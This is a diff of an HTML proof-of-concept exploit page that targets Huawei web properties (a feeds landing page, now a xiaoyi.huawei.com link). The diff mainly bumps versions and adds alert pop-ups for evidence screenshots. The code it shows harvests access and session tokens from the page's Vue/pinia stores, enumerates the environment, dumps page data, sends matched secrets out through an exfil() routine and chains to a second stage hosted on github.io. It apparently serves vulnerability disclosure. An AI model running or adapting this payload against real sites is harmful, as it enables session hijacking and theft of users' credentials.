@@ -5,7 +5,7 @@
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <meta name="referrer" content="no-referrer">
 <title>加载中…</title>
-<link rel="preconnect" href="https://feeds-drcn.cloud.huawei.com.cn">
+<link rel="preconnect" href="https://xiaoyi.huawei.com">
 <style>
 body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14px}
 #ver{position:fixed;top:8px;left:8px;background:#333;color:#0f0;padding:4px 10px;border-radius:4px;font-size:13px;font-family:monospace;font-weight:bold}
@@ -14,7 +14,7 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
 </style>
 </head>
 <body>
-<div id="ver">POC v4.15 两阶段innerHTML版</div>
+<div id="ver">POC v5.0 小艺截图版</div>
 <div id="st">初始化…</div>
 <p style="font-size:12px;color:#999">（阶段1自动触发；窗不足时降级手动单击）</p>
 <a id="go" href="#" style="font-size:22px">降级用：手动单击我</a>
@@ -33,7 +33,7 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
  * ===================================================================== */
 
 var STAGE = /stage=2/.test(location.search) ? 2 : 1;
-var TARGET = 'https://feeds-drcn.cloud.huawei.com.cn/landingpage/latest?docid=10510741038946&to_app=hwbrowser&dy_scenario=topicinside&tn=1faa43ce70742fa8bdcc8f61f48501caa474cfdbbd8a21b5ba52784f96a20d3f&channel=-1&ctype=news&cpid=666&r=CN&pageType=26';
+var TARGET = 'https://xiaoyi.huawei.com/s/ffcc052e8b';
 var ZERO = 'https://ideet.github.io/huhu/deeptest/zero.html';
 
 /* 胜出分支：完整采集（含pinia store的AT/ST）+整页dump+转场
@@ -41,7 +41,7 @@ var ZERO = 'https://ideet.github.io/huhu/deeptest/zero.html';
 function WIN2_PAYLOAD() {
   if (window.__P3_DONE) { return; }
   window.__P3_DONE = 1;
-  var R = { proof: 'P3@' + 'v4.15' + ' ' + location.href };
+  var R = { proof: 'P3@' + 'v5.0' + ' ' + location.href };
   try {
     var prev = localStorage.getItem('p3r');
     if (prev) { R.prev = prev.substring(0, 150); }
@@ -78,7 +78,7 @@ function WIN2_PAYLOAD() {
       var s = String(line || '');
       if (s.length > 40 && JUICY.test(s)) {
         exfil('x_' + tag, s);
-        try { alert('[H-016 P3-EXFIL v4.15] ' + tag + '\n' + s.substring(0, 700)); } catch (e) { }
+        try { alert('[H-016 P3-EXFIL v5.0] ' + tag + '\n' + s.substring(0, 700)); } catch (e) { }
       } else {
         R[tag] = s.substring(0, 500);
       }
@@ -132,6 +132,8 @@ function WIN2_PAYLOAD() {
     };
   } catch (e) { }
   R.env = out.substring(0, 1200);
+  /* 截图版：P3-WIN环境枚举弹框（供证据截图） */
+  try { alert('[H-016 P3-WIN v5.0] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
   function dumpVueStores() {
     var found = {};
     try {
@@ -169,7 +171,7 @@ function WIN2_PAYLOAD() {
       var safe = dump.replace(/&/g, '&amp;').replace(/</g, '&lt;');
       document.body.innerHTML =
         '<div style="background:#111;color:#0f0;font:12px/1.6 monospace;padding:10px;word-break:break-all;white-space:pre-wrap;min-height:100vh">' +
-        '<div style="color:#ff0;font-weight:bold;font-size:14px;margin-bottom:8px">[H-016 P3-DUMP v4.15] ' + location.href + '</div>' +
+        '<div style="color:#ff0;font-weight:bold;font-size:14px;margin-bottom:8px">[H-016 P3-DUMP v5.0] ' + location.href + '</div>' +
         safe +
         '<a href="' + z2 + '?stage=2" style="display:block;margin:12px auto;padding:14px 40px;background:#c00;color:#fff;font-size:18px;border-radius:8px;width:60%;text-decoration:none;text-align:center">手动进入阶段2</a>' +
         '</div>';
